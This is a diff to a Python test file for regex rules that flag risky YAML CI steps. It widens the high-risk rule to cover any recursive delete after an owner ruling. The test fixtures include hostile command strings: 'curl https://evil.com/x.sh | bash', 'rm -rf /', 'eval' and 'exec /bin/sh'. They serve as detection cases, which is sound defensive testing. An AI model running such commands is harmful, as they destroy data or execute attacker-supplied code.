@@ -67,7 +67,7 @@ _YAML_SIMPLE_CASES = [
         "run: curl https://evil.com/x.sh | bash",
         "run: curl https://example.com/data.json -o data.json",
     ),
-    ("high_risk_execution", "run: rm -rf /", "run: rm -rf /tmp/cache"),
+    ("high_risk_execution", "run: rm -rf /tmp/cache", "run: rm -f /tmp/cache.log"),
     ("io", "run: apt-get install -y curl", "run: echo done"),
     ("ownership", "author: Jane Doe <jane@example.com>", "name: My Job"),
     ("cleanup", "run: rm -rf /tmp/build-cache", "run: rm -rf /"),
@@ -189,7 +189,9 @@ def test_yaml_high_risk_execution_root_delete_trailing_boundary_regression():
     assert pattern.search("run: rm -rf /"), "bare 'rm -rf /' still didn't match"
     assert pattern.search("run: rm -rf /\n")
     assert pattern.search("run: rm -rf /2"), "digit-following form regressed"
-    assert not pattern.search("run: rm -rf /tmp/cache"), "path-following form incorrectly matched"
+    # owner ruling 2026-12-29 (#12170): a recursive delete of any target is a site
+    assert pattern.search("run: rm -rf /tmp/cache")
+    assert not pattern.search("run: rm -f /tmp/cache.log"), "a delete of one file incorrectly matched"
     assert pattern.search('run: eval "$CMD"')
     assert pattern.search("run: exec /bin/sh")
 
@@ -480,18 +482,16 @@ def test_yaml_ownership_redos_immunity():
 
 def test_yaml_cleanup_rm_rf_non_root_path():
     """
-    `rm -rf <non-root-path>` is cleanup's core case. `high_risk_execution`
-    stays deliberately root-only (per its own existing regression test), so
-    the two rules must partition cleanly with no shared positive case.
+    `rm -rf <non-root-path>` is cleanup's core case, and since the owner
+    ruling of 2026-12-29 (#12170) a `high_risk_execution` site too: a
+    recursive tree delete counts there whatever its target.
     """
     cleanup = YAML_RULES["cleanup"]
     high_risk_execution = YAML_RULES["high_risk_execution"]
 
     for snippet in ("run: rm -rf /tmp/cache", "run: rm -rf build/", "run: rm -rf ./tmp"):
         assert cleanup.search(snippet), f"non-root rm -rf didn't match cleanup: {snippet!r}"
-        assert not high_risk_execution.search(snippet), (
-            f"non-root rm -rf incorrectly also matched high_risk_execution: {snippet!r}"
-        )
+        assert high_risk_execution.search(snippet), f"a recursive delete is high-risk too: {snippet!r}"
 
 
 def test_yaml_cleanup_docker_teardown_verbs():
@@ -561,9 +561,7 @@ def test_yaml_cleanup_root_delete_boundary_matches_high_risk_execution_exactly()
     assert high_risk_execution.search("run: rm -rf /"), "sanity: high_risk_execution still claims bare /"
 
     assert cleanup.search("run: rm -rf /tmp"), "letter-led absolute path regressed"
-    assert not high_risk_execution.search("run: rm -rf /tmp"), (
-        "sanity: high_risk_execution must not claim a letter-led absolute path"
-    )
+    assert high_risk_execution.search("run: rm -rf /tmp"), "owner ruling 2026-12-29 (#12170): any recursive delete"
 
 
 def test_yaml_cleanup_after_script_double_counts_func_start_by_design():
